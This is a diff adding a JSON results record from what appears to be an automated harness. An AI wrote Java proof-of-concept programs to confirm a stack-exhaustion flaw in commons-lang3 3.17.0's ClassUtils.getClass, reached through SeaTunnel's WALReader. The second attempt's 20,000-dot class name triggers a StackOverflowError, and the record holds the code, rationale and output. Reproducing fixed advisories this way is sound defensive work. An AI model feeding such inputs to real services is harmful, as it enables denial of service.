@@ -1,0 +1,102 @@
+{
+ "eid": "seatunnel-commons-lang3-3.18.0",
+ "component": "org.apache.commons:commons-lang3",
+ "version": "3.17.0",
+ "fixed": "3.18.0",
+ "verdict": "triggered",
+ "attempts": [
+  {
+   "eid": "seatunnel-commons-lang3-3.18.0",
+   "attempt": 1,
+   "usage": {
+    "completion_tokens": 11081,
+    "completion_tokens_details": {
+     "reasoning_tokens": 9771,
+     "text_tokens": 1309
+    },
+    "prompt_tokens": 1752,
+    "prompt_tokens_details": {
+     "cached_tokens": 512,
+     "image_tokens": 0,
+     "text_tokens": 1752
+    },
+    "total_tokens": 12833
+   },
+   "finish_reason": "stop",
+   "elapsed": 62.6,
+   "plan": {
+    "surface": "ClassUtils.getClass(String) with a runtime-controlled array-style class name",
+    "files": [
+     {
+      "path": "ClassUtilsStackOverflowRepro.java",
+      "content": "import java.io.IOException;\nimport java.io.InputStream;\nimport java.util.Properties;\nimport java.util.concurrent.atomic.AtomicReference;\nimport org.apache.commons.lang3.ClassUtils;\n\npublic class ClassUtilsStackOverflowRepro {\n    public static void main(String[] args) {\n        System.out.println(\"LIBVERSION=\" + libraryVersion());\n\n        try {\n            Class<?> c = ClassUtils.getClass(\"java.lang.String\");\n            System.out.println(\"NORMAL_LOOKUP=\" + c.getName());\n        } catch (Throwable t) {\n            System.out.println(\"NORMAL_LOOKUP_ERROR=\" + t.getClass().getName());\n        }\n\n        int depth = 5000;\n        StringBuilder sb = new StringBuilder(\"java.lang.String\");\n        for (int i = 0; i < depth; i++) {\n            sb.append(\"[]\");\n        }\n        String runtimeClassName = sb.toString();\n        System.out.println(\"ATTACK_INPUT_LENGTH=\" + runtimeClassName.length());\n        System.out.println(\"ATTACK_ARRAY_DEPTH=\" + depth);\n\n        AtomicReference<Throwable> failure = new AtomicReference<Throwable>();\n        AtomicReference<Class<?>> success = new AtomicReference<Class<?>>();\n        Runnable task = new Runnable() {\n            public void run() {\n                try {\n                    success.set(ClassUtils.getClass(runtimeClassName));\n                } catch (Throwable t) {\n                    failure.set(t);\n                }\n            }\n        };\n\n        Thread worker = new Thread(null, task, \"classutils-attacker\", 256 * 1024);\n        worker.setDaemon(true);\n        worker.start();\n        try {\n            worker.join(10000L);\n        } catch (InterruptedException e) {\n            Thread.currentThread().interrupt();\n        }\n\n        if (worker.isAlive()) {\n            System.out.println(\"THREAD_STATE=ALIVE_AFTER_TIMEOUT\");\n            System.out.println(\"RESULT=RESOURCE_EXHAUSTED\");\n            return;\n        }\n\n        Throwable thrown = failure.get();\n        if (thrown != null) {\n            System.out.println(\"THROWN=\" + thrown.getClass().getName());\n            if (thrown instanceof StackOverflowError) {\n                System.out.println(\"OBSERVED=StackOverflowError in ClassUtils.getClass on runtime array-name input\");\n                System.out.println(\"RESULT=STACK_EXHAUSTED\");\n            } else if (thrown instanceof ClassNotFoundException) {\n                System.out.println(\"OBSERVED=ClassNotFoundException\");\n                System.out.println(\"RESULT=REJECTED_BY_LIBRARY\");\n            } else {\n                System.out.println(\"OBSERVED=other throwable\");\n                System.out.println(\"RESULT=NO_FAULT\");\n            }\n            return;\n        }\n\n        if (success.get() != null) {\n            System.out.println(\"RETURNED=\" + success.get().getName());\n        }\n        System.out.println(\"RESULT=NO_FAULT\");\n    }\n\n    private static String libraryVersion() {\n        Package p = ClassUtils.class.getPackage();\n        if (p != null) {\n            String v = p.getImplementationVersion();\n            if (v != null && v.length() > 0) {\n                return v;\n            }\n        }\n        try (InputStream in = ClassUtils.class.getResourceAsStream(\"/META-INF/maven/org.apache.commons/commons-lang3/pom.properties\")) {\n            if (in != null) {\n                Properties props = new Properties();\n                props.load(in);\n                String v = props.getProperty(\"version\");\n                if (v != null && v.length() > 0) {\n                    return v;\n                }\n            }\n        } catch (IOException ignored) {\n        }\n        try (InputStream in = ClassUtils.class.getResourceAsStream(\"/META-INF/MANIFEST.MF\")) {\n            if (in != null) {\n                java.util.jar.Manifest mf = new java.util.jar.Manifest(in);\n                String v = mf.getMainAttributes().getValue(\"Implementation-Version\");\n                if (v == null) {\n                    v = mf.getMainAttributes().getValue(\"Bundle-Version\");\n                }\n                if (v != null && v.length() > 0) {\n                    return v;\n                }\n            }\n        } catch (IOException ignored) {\n        }\n        return \"UNKNOWN\";\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "ClassUtilsStackOverflowRepro"
+    },
+    "expect": {
+     "fault_token": "STACK_EXHAUSTED",
+     "why": "In commons-lang3 3.17.0 ClassUtils.getClass recurses on each trailing array suffix before loading the component class, so a runtime class name containing thousands of [] suffixes exhausts the thread stack and throws StackOverflowError."
+    },
+    "rationale": "The downstream call site passes a runtime string to ClassUtils.getClass. The program first verifies a normal lookup, then builds a long runtime-derived array class name and calls ClassUtils.getClass on a worker with a small stack. It reports LIBVERSION from the loaded commons-lang3 package or jar metadata, catches the actual Throwable, and emits STACK_EXHAUSTED only if a real StackOverflowError is observed."
+   },
+   "rc": 0,
+   "elapsed_run": 0.61,
+   "stdout": "LIBVERSION=3.17.0\r\nNORMAL_LOOKUP=java.lang.String\r\nATTACK_INPUT_LENGTH=10016\r\nATTACK_ARRAY_DEPTH=5000\r\nTHROWN=java.lang.ClassNotFoundException\r\nOBSERVED=ClassNotFoundException\r\nRESULT=REJECTED_BY_LIBRARY\r\n",
+   "stderr": "",
+   "grade": "clean",
+   "token": "REJECTED_BY_LIBRARY",
+   "why": "the program reported safe handling"
+  },
+  {
+   "eid": "seatunnel-commons-lang3-3.18.0",
+   "attempt": 2,
+   "usage": {
+    "completion_tokens": 27503,
+    "completion_tokens_details": {
+     "reasoning_tokens": 24956,
+     "text_tokens": 2546
+    },
+    "prompt_tokens": 3848,
+    "prompt_tokens_details": {
+     "cached_tokens": 1536,
+     "image_tokens": 0,
+     "text_tokens": 3848
+    },
+    "total_tokens": 31351
+   },
+   "finish_reason": "stop",
+   "elapsed": 163.3,
+   "plan": {
+    "surface": "org.apache.commons.lang3.ClassUtils.getClass(String) (reached through getClass(String, boolean) -> getClass(ClassLoader, String, boolean)) fed a class name that is built at run time, exactly like WALReader.java:144 passing resolveClassName(className) into ClassUtils.getClass(...)",
+    "files": [
+     {
+      "path": "ClassUtilsRecursionRepro.java",
+      "content": "import java.io.IOException;\nimport java.io.InputStream;\nimport java.util.Properties;\nimport org.apache.commons.lang3.ClassUtils;\n\npublic class ClassUtilsRecursionRepro {\n\n    private static final class Outcome {\n        final String label;\n        final int dots;\n        final int length;\n        volatile Class<?> result;\n        volatile Throwable thrown;\n        volatile boolean alive;\n        long elapsedMs;\n        String startError;\n\n        Outcome(final String label, final int dots, final int length) {\n            this.label = label;\n            this.dots = dots;\n            this.length = length;\n        }\n    }\n\n    public static void main(final String[] args) {\n        System.out.println(\"LIBVERSION=\" + libraryVersion());\n        System.out.println(\"SURFACE=ClassUtils.getClass(String) called with a class name built at run time\");\n\n        try {\n            System.out.println(\"SANITY_LOOKUP=\" + ClassUtils.getClass(\"java.lang.String\").getName());\n        } catch (final Throwable t) {\n            System.out.println(\"SANITY_LOOKUP_ERROR=\" + t.getClass().getName());\n        }\n\n        final Outcome[] runs = new Outcome[] {\n                run(\"dotted-20000-stack512k\", dotted(20000), 512L * 1024L, 25000L),\n                run(\"dotted-20000-stack256k\", dotted(20000), 256L * 1024L, 15000L),\n                run(\"brackets-3000-stack256k\", bracketed(3000), 256L * 1024L, 10000L)\n        };\n\n        Outcome fault = null;\n        Outcome notFound = null;\n        Outcome success = null;\n        Outcome other = null;\n        Outcome hung = null;\n\n        for (int i = 0; i < runs.length; i++) {\n            final Outcome o = runs[i];\n            System.out.println(\"RUN\" + i + \"=\" + o.label);\n            System.out.println(\"RUN\" + i + \"_INPUT_LENGTH=\" + o.length);\n            System.out.println(\"RUN\" + i + \"_INPUT_DOTS=\" + o.dots);\n            System.out.println(\"RUN\" + i + \"_ELAPSED_MS=\" + o.elapsedMs);\n            if (o.startError != null) {\n                System.out.println(\"RUN\" + i + \"_START_ERROR=\" + o.startError);\n            }\n            if (o.alive) {\n                System.out.println(\"RUN\" + i + \"_STATE=STILL_RUNNING_AFTER_TIMEOUT\");\n            }\n            if (o.thrown != null) {\n                System.out.println(\"RUN\" + i + \"_THROWN=\" + o.thrown.getClass().getName());\n            }\n            if (o.result != null) {\n                System.out.println(\"RUN\" + i + \"_RETURNED=\" + o.result.getName());\n            }\n\n            boolean soeInClassUtils = false;\n            if (o.thrown instanceof StackOverflowError) {\n                final StackTraceElement[] frames = o.thrown.getStackTrace();\n                System.out.println(\"RUN\" + i + \"_SOE_STACK_FRAMES=\" + frames.length);\n                for (int f = 0; f < frames.length; f++) {\n                    if (\"org.apache.commons.lang3.ClassUtils\".equals(frames[f].getClassName())) {\n                        soeInClassUtils = true;\n                        break;\n                    }\n                }\n                System.out.println(\"RUN\" + i + \"_SOE_IN_CLASSUTILS=\" + soeInClassUtils);\n            }\n\n            if (soeInClassUtils) {\n                if (fault == null) {\n                    fault = o;\n                }\n            } else if (o.thrown instanceof ClassNotFoundException) {\n                if (notFound == null) {\n                    notFound = o;\n                }\n            } else if (o.result != null) {\n                if (success == null) {\n                    success = o;\n                }\n            } else if (o.alive) {\n                if (hung == null) {\n                    hung = o;\n                }\n            } else if (o.thrown != null) {\n                if (other == null) {\n                    other = o;\n                }\n            }\n        }\n\n        if (fault != null) {\n            System.out.println(\"OBSERVED=StackOverflowError propagated out of ClassUtils.getClass for a runtime-built class name (\"\n                    + fault.label + \", length=\" + fault.length + \", dots=\" + fault.dots + \")\");\n            System.out.println(\"RESULT=STACK_EXHAUSTED\");\n        } else if (success != null) {\n            System.out.println(\"OBSERVED=ClassUtils.getClass resolved \" + success.result.getName());\n            System.out.println(\"RESULT=NO_FAULT\");\n        } else if (notFound != null) {\n            System.out.println(\"OBSERVED=ClassUtils.getClass rejected every long runtime-built name with ClassNotFoundException\");\n            System.out.println(\"RESULT=REJECTED_BY_LIBRARY\");\n        } else if (hung != null) {\n            System.out.println(\"OBSERVED=ClassUtils.getClass still running after timeout on \" + hung.label);\n            System.out.println(\"RESULT=RESOURCE_EXHAUSTED\");\n        } else if (other != null) {\n            System.out.println(\"OBSERVED=unexpected throwable \" + other.thrown.getClass().getName());\n            System.out.println(\"RESULT=NO_FAULT\");\n        } else {\n            System.out.println(\"OBSERVED=no observation recorded\");\n            System.out.println(\"RESULT=NO_FAULT\");\n        }\n        System.out.flush();\n    }\n\n    private static Outcome run(final String label, final String className, final long stackBytes, final long timeoutMs) {\n        final Outcome out = new Outcome(label, countDots(className), className.length());\n        final Runnable task = new Runnable() {\n            public void run() {\n                try {\n                    out.result = ClassUtils.getClass(className);\n                } catch (final Throwable t) {\n                    out.thrown = t;\n                }\n            }\n        };\n        Thread worker;\n        try {\n            worker = new Thread(null, task, \"classutils-attacker\", stackBytes);\n            worker.setDaemon(true);\n            worker.start();\n        } catch (final Throwable t) {\n            out.startError = t.getClass().getName();\n            return out;\n        }\n        final long start = System.currentTimeMillis();\n        try {\n            worker.join(timeoutMs);\n        } catch (final InterruptedException e) {\n            Thread.currentThread().interrupt();\n        }\n        out.elapsedMs = System.currentTimeMillis() - start;\n        out.alive = worker.isAlive();\n        return out;\n    }\n\n    private static String dotted(final int dots) {\n        final StringBuilder sb = new StringBuilder(\"a\");\n        for (int i = 0; i < dots; i++) {\n            sb.append(\".a\");\n        }\n        return sb.toString();\n    }\n\n    private static String bracketed(final int dims) {\n        final StringBuilder sb = new StringBuilder(\"java.lang.String\");\n        for (int i = 0; i < dims; i++) {\n            sb.append(\"[]\");\n        }\n        return sb.toString();\n    }\n\n    private static int countDots(final String s) {\n        int c = 0;\n        for (int i = 0; i < s.length(); i++) {\n            if (s.charAt(i) == '.') {\n                c++;\n            }\n        }\n        return c;\n    }\n\n    private static String libraryVersion() {\n        final Package p = ClassUtils.class.getPackage();\n        if (p != null) {\n            final String v = p.getImplementationVersion();\n            if (v != null && !v.isEmpty()) {\n                return v;\n            }\n        }\n        try (InputStream in = ClassUtils.class.getResourceAsStream(\"/META-INF/maven/org.apache.commons/commons-lang3/pom.properties\")) {\n            if (in != null) {\n                final Properties props = new Properties();\n                props.load(in);\n                final String v = props.getProperty(\"version\");\n                if (v != null && !v.isEmpty()) {\n                    return v;\n                }\n            }\n        } catch (final IOException ignored) {\n            // fall through\n        }\n        return \"UNKNOWN\";\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "ClassUtilsRecursionRepro"
+    },
+    "expect": {
+     "fault_token": "STACK_EXHAUSTED",
+     "why": "In commons-lang3 3.17.0 the inner-class fallback in ClassUtils.getClass(ClassLoader, String, boolean) is recursive: on ClassNotFoundException it replaces the last '.' with '$' and calls getClass again with the same-length string. A runtime-built name containing N dots therefore drives N nested calls, so a caller-supplied class name (the WALReader pattern resolveClassName(className) -> ClassUtils.getClass(...)) produces a StackOverflowError that escapes into the caller; 3.18.0 replaced this with a bounded/iterative resolution."
+    },
+    "rationale": "The previous attempt used 'java.lang.String[]'*5000, which exercises toCanonicalName's iterative array-bracket branch and only yields ClassNotFoundException - it never reaches the recursive inner-class retry. The advisory's 'uncontrolled recursion ... on very long inputs' lives in the dotted-name retry path: getClass collapses the last '.' to '$' and recurses per dot. The program therefore builds the class name at run time (as the downstream call site does), calls the real ClassUtils.getClass(String) exactly like WALReader.java:144, runs several long name shapes in worker threads with explicit stack sizes and timeouts, inspects the actual throwable and its frames (verifying org.apache.commons.lang3.ClassUtils appears in the StackOverflowError trace), and reports STACK_EXHAUSTED only if a StackOverflowError really escaped from the library; otherwise it reports the observed ClassNotFoundException or success. LIBVERSION is read from the jar's package/pom metadata at run time, not hard-coded."
+   },
+   "rc": 0,
+   "elapsed_run": 4.0,
+   "stdout": "LIBVERSION=3.17.0\r\nSURFACE=ClassUtils.getClass(String) called with a class name built at run time\r\nSANITY_LOOKUP=java.lang.String\r\nRUN0=dotted-20000-stack512k\r\nRUN0_INPUT_LENGTH=40001\r\nRUN0_INPUT_DOTS=20000\r\nRUN0_ELAPSED_MS=2343\r\nRUN0_THROWN=java.lang.StackOverflowError\r\nRUN0_SOE_STACK_FRAMES=1024\r\nRUN0_SOE_IN_CLASSUTILS=true\r\nRUN1=dotted-20000-stack256k\r\nRUN1_INPUT_LENGTH=40001\r\nRUN1_INPUT_DOTS=20000\r\nRUN1_ELAPSED_MS=956\r\nRUN1_THROWN=java.lang.StackOverflowError\r\nRUN1_SOE_STACK_FRAMES=1024\r\nRUN1_SOE_IN_CLASSUTILS=true\r\nRUN2=brackets-3000-stack256k\r\nRUN2_INPUT_LENGTH=6016\r\nRUN2_INPUT_DOTS=2\r\nRUN2_ELAPSED_MS=2\r\nRUN2_THROWN=java.lang.ClassNotFoundException\r\nOBSERVED=StackOverflowError propagated out of ClassUtils.getClass for a runtime-built class name (dotted-20000-stack512k, length=40001, dots=20000)\r\nRESULT=STACK_EXHAUSTED\r\n",
+   "stderr": "",
+   "grade": "fault",
+   "token": "STACK_EXHAUSTED",
+   "why": "the program reported an adverse effect"
+  }
+ ],
+ "token": "STACK_EXHAUSTED",
+ "attempt_used": 2,
+ "wall_s": 230.5
+}
